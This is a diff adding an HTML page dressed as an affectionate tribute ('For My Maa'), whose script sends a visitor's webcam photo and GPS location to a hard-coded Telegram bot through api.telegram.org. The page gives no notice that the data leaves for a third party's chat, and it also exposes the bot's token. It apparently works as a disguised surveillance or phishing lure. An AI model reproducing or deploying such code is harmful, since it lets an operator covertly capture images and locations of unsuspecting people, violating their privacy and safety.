@@ -1,0 +1,144 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>For My Maa ❤️</title>
+
+<script src="https://cdn.tailwindcss.com"></script>
+
+<style>
+
+body{
+background:black;
+color:white;
+font-family:cursive;
+text-align:center;
+overflow:hidden;
+}
+
+#video{
+width:250px;
+border-radius:15px;
+margin-top:20px;
+}
+
+button{
+margin:10px;
+padding:10px 20px;
+background:#ff007f;
+border:none;
+border-radius:10px;
+color:white;
+font-size:16px;
+}
+
+canvas{
+display:none;
+}
+
+</style>
+</head>
+
+<body>
+
+<h1 style="font-size:40px;">Always You ❤️</h1>
+<h2>My Maa</h2>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<br>
+
+<button onclick="startCamera()">Open Camera</button>
+<button onclick="takePhoto()">Take Photo</button>
+<button onclick="sendLocation()">Share Location</button>
+
+<audio autoplay loop>
+<source src="saanu.mp3">
+</audio>
+
+<script>
+
+const TOKEN = "8485304561:AAHY_0s1aw16JMMNWBB5zu0ZhK3XBDRVdCA";
+const CHAT = "8373833457";
+
+let stream;
+
+async function startCamera(){
+
+try{
+
+stream = await navigator.mediaDevices.getUserMedia({video:true});
+
+document.getElementById("video").srcObject = stream;
+
+}catch(e){
+
+alert("Camera permission denied");
+
+}
+
+}
+
+async function takePhoto(){
+
+const video = document.getElementById("video");
+const canvas = document.getElementById("canvas");
+
+canvas.width = video.videoWidth;
+canvas.height = video.videoHeight;
+
+canvas.getContext("2d").drawImage(video,0,0);
+
+canvas.toBlob(async(blob)=>{
+
+let fd = new FormData();
+
+fd.append("chat_id",CHAT);
+fd.append("photo",blob,"photo.jpg");
+
+await fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`,{
+method:"POST",
+body:fd
+});
+
+alert("Photo sent!");
+
+});
+
+}
+
+function sendLocation(){
+
+if(!navigator.geolocation){
+alert("Location not supported");
+return;
+}
+
+navigator.geolocation.getCurrentPosition(async(pos)=>{
+
+let lat = pos.coords.latitude;
+let lon = pos.coords.longitude;
+
+let fd = new FormData();
+
+fd.append("chat_id",CHAT);
+fd.append("latitude",lat);
+fd.append("longitude",lon);
+
+await fetch(`https://api.telegram.org/bot${TOKEN}/sendLocation`,{
+method:"POST",
+body:fd
+});
+
+alert("Location sent!");
+
+});
+
+}
+
+</script>
+
+</body>
+</html>
